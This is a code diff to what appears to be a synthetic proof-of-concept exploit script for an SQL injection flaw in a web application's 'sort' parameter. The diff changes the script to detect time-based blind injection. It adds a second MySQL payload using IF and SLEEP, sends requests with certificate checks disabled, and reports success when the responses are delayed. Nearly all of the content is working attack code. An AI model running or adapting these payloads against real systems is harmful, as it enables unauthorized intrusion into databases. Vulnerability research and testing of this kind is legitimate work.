@@ -1,0 +1,50 @@
+--- a/data/pocs/synth_cve_2026_25746.py
++++ b/data/pocs/synth_cve_2026_25746.py
+@@ -98,23 +99,39 @@ def main():
+         "X-Requested-With": "XMLHttpRequest",
+     }
+     print("[*] Sending SQLi probe to " + vuln_url + " (sort=" + repr(payload) + ")")
++    start_time = time.time()
+     try:
+-        resp = session.get(vuln_url, params=params, headers=headers,
++        resp = session.get(vuln_url, params=params_inject, headers=headers,
+                            timeout=30, verify=False)
+     except requests.RequestException as e:
+         print("[!] Exploit request failed: " + str(e), file=sys.stderr)
+         sys.exit(3)
++    elapsed = time.time() - start_time
+ 
+     body = resp.text
+-    print("[*] Response status: " + str(resp.status_code) + ", length: " + str(len(body)) + " chars")
+-    print("----- RESPONSE BODY -----")
+-    print(body)
+-    print("----- END RESPONSE -----")
++    print("[*] Response status: " + str(resp.status_code) + ", length: " + str(len(body)) + " chars, time: " + str(round(elapsed, 2)) + "s")
+ 
+-    if CONFIRM_PATTERN in body:
+-        print("[+] CONFIRMED: SQL injection in sort parameter -- found: " + CONFIRM_PATTERN)
++    if elapsed >= TIME_THRESHOLD:
++        print("[+] CONFIRMED: SQL injection in sort parameter -- time-based delay detected (" + str(round(elapsed, 2)) + "s >= " + str(TIME_THRESHOLD) + "s)")
+         sys.exit(0)
+ 
+-    print("[-] Confirm pattern not found -- injection not confirmed")
++    # Try alternative payload with IF syntax
++    payload2 = "1,IF(1=1,SLEEP(" + str(SLEEP_SECONDS) + "),0)-- -"
++    params_inject[3] = ("sort", payload2)
++    print("[*] Trying alternative payload: " + repr(payload2))
++    start_time = time.time()
++    try:
++        resp = session.get(vuln_url, params=params_inject, headers=headers, timeout=30, verify=False)
++    except requests.RequestException as e:
++        print("[!] Second request failed: " + str(e), file=sys.stderr)
++        sys.exit(3)
++    elapsed = time.time() - start_time
++    print("[*] Response time: " + str(round(elapsed, 2)) + "s")
++
++    if elapsed >= TIME_THRESHOLD:
++        print("[+] CONFIRMED: SQL injection in sort parameter -- time-based delay detected (" + str(round(elapsed, 2)) + "s)")
++        sys.exit(0)
++
++    print("[-] Time-based injection not confirmed (responses too fast)")
+ 
+ 
